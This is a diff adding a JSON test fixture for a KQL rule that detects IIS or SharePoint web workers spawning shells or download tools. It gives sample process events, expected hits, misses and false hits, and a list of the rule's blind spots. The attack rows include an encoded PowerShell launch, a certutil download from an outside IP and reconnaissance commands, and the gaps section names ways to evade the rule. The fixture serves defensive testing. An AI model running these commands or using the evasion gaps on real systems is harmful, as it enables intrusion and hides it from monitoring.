@@ -1,0 +1,43 @@
+{
+  "mapping_id": "KQL-T1190-003",
+  "kql_sha256": "a62aad8b06ad2035aa14b54fde772ab22419a07d13f305d2b3611277a7aa55b5",
+  "anchor": "1h",
+  "summary": "An IIS or SharePoint worker starts a shell or a download tool; the worker is recognised by words in its own command line.",
+  "tables": [
+    {
+      "name": "DeviceProcessEvents",
+      "schema": "https://learn.microsoft.com/en-us/defender-xdr/advanced-hunting-deviceprocessevents-table",
+      "columns": {"Timestamp":"datetime","DeviceName":"string","InitiatingProcessFileName":"string","InitiatingProcessCommandLine":"string","FileName":"string","ProcessCommandLine":"string","AccountName":"string"},
+      "rows": [
+        {"note":"IIS worker with its configuration under inetpub starts an encoded PowerShell","kind":"attack","outcome":"hit","values":{"Timestamp":"5m","DeviceName":"web01.example.com","InitiatingProcessFileName":"w3wp.exe","InitiatingProcessCommandLine":"c:\\windows\\system32\\inetsrv\\w3wp.exe -ap \"Shop\" -v \"v4.0\" -l \"webengine4.dll\" -h \"C:\\inetpub\\temp\\apppools\\Shop\\Shop.config\"","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -nop -enc SQBFAFgA","AccountName":"iis apppool\\shop"}},
+        {"note":"SharePoint worker downloads a file with certutil","kind":"attack","outcome":"hit","values":{"Timestamp":"9m","DeviceName":"sp01.example.com","InitiatingProcessFileName":"w3wp.exe","InitiatingProcessCommandLine":"c:\\windows\\system32\\inetsrv\\w3wp.exe -ap \"SharePoint - 80\" -v \"v4.0\" -l \"webengine4.dll\" -h \"C:\\inetpub\\temp\\apppools\\SharePoint - 80\\SharePoint - 80.config\"","FileName":"certutil.exe","ProcessCommandLine":"certutil.exe -urlcache -split -f http://198.51.100.7/a.txt C:\\ProgramData\\a.txt","AccountName":"example\\sp_farm"}},
+        {"note":"three days before the anchor and still returned: the rule has no time filter of its own","kind":"attack","outcome":"hit","values":{"Timestamp":"-3d","DeviceName":"web04.example.com","InitiatingProcessFileName":"w3wp.exe","InitiatingProcessCommandLine":"c:\\windows\\system32\\inetsrv\\w3wp.exe -ap \"Shop\" -v \"v4.0\" -l \"webengine4.dll\" -h \"C:\\inetpub\\temp\\apppools\\Shop\\Shop.config\"","FileName":"cmd.exe","ProcessCommandLine":"cmd.exe /c net user","AccountName":"iis apppool\\shop"}},
+        {"note":"PowerShell 7 (pwsh.exe) is not in the list of started processes","kind":"attack","outcome":"gap","values":{"Timestamp":"14m","DeviceName":"web01.example.com","InitiatingProcessFileName":"w3wp.exe","InitiatingProcessCommandLine":"c:\\windows\\system32\\inetsrv\\w3wp.exe -ap \"Shop\" -v \"v4.0\" -l \"webengine4.dll\" -h \"C:\\inetpub\\temp\\apppools\\Shop\\Shop.config\"","FileName":"pwsh.exe","ProcessCommandLine":"pwsh.exe -nop -c \"whoami\"","AccountName":"iis apppool\\shop"}},
+        {"note":"the worker's configuration lies outside inetpub, so none of the three words is in its command line","kind":"attack","outcome":"gap","values":{"Timestamp":"18m","DeviceName":"web07.example.com","InitiatingProcessFileName":"w3wp.exe","InitiatingProcessCommandLine":"c:\\windows\\system32\\inetsrv\\w3wp.exe -ap \"Portal\" -v \"v4.0\" -l \"webengine4.dll\" -h \"D:\\IISConfig\\apppools\\Portal\\Portal.config\"","FileName":"cmd.exe","ProcessCommandLine":"cmd.exe /c whoami","AccountName":"iis apppool\\portal"}},
+        {"note":"\"SharePointServices\" is one term: has matches whole terms, so \"SharePoint\" does not match it","kind":"attack","outcome":"gap","values":{"Timestamp":"22m","DeviceName":"web08.example.com","InitiatingProcessFileName":"w3wp.exe","InitiatingProcessCommandLine":"c:\\windows\\system32\\inetsrv\\w3wp.exe -ap \"SharePointServices\" -v \"v4.0\" -l \"webengine4.dll\" -h \"E:\\webconfig\\SharePointServices\\SharePointServices.config\"","FileName":"cmd.exe","ProcessCommandLine":"cmd.exe /c whoami","AccountName":"iis apppool\\sharepointservices"}},
+        {"note":"the task scheduler service starts a maintenance script","kind":"benign","outcome":"quiet","values":{"Timestamp":"30m","DeviceName":"web01.example.com","InitiatingProcessFileName":"svchost.exe","InitiatingProcessCommandLine":"C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s Schedule","FileName":"cmd.exe","ProcessCommandLine":"cmd.exe /c \"C:\\Scripts\\rotate-logs.cmd\"","AccountName":"system"}},
+        {"note":"a web application that runs an administrative script through cscript","kind":"benign","outcome":"false hit","values":{"Timestamp":"40m","DeviceName":"app03.example.com","InitiatingProcessFileName":"w3wp.exe","InitiatingProcessCommandLine":"c:\\windows\\system32\\inetsrv\\w3wp.exe -ap \"Reports\" -v \"v4.0\" -l \"webengine4.dll\" -h \"C:\\inetpub\\temp\\apppools\\Reports\\Reports.config\"","FileName":"cscript.exe","ProcessCommandLine":"cscript.exe //nologo D:\\Apps\\Reports\\export.vbs","AccountName":"iis apppool\\reports"}}
+      ]
+    }
+  ],
+  "expect": {
+    "rows": 4,
+    "present": [
+      {"DeviceName":"web01.example.com","FileName":"powershell.exe"},
+      {"DeviceName":"sp01.example.com","FileName":"certutil.exe"},
+      {"DeviceName":"web04.example.com","FileName":"cmd.exe"},
+      {"DeviceName":"app03.example.com","FileName":"cscript.exe"}
+    ],
+    "absent": [
+      {"FileName":"pwsh.exe"},
+      {"DeviceName":"web07.example.com"},
+      {"DeviceName":"web08.example.com"},
+      {"InitiatingProcessFileName":"svchost.exe"}
+    ]
+  },
+  "gaps": [
+    "The rule recognises the worker by the words inetpub, SharePoint or wwwroot in its command line. A worker configured elsewhere, or a pool whose name only contains one of the words as part of a longer term, is not reported.",
+    "pwsh.exe and tools started directly (whoami.exe, net.exe) are not in the list of started processes.",
+    "The rule has no time filter. The period it covers is whatever the schedule or the person running it sets."
+  ]
+}
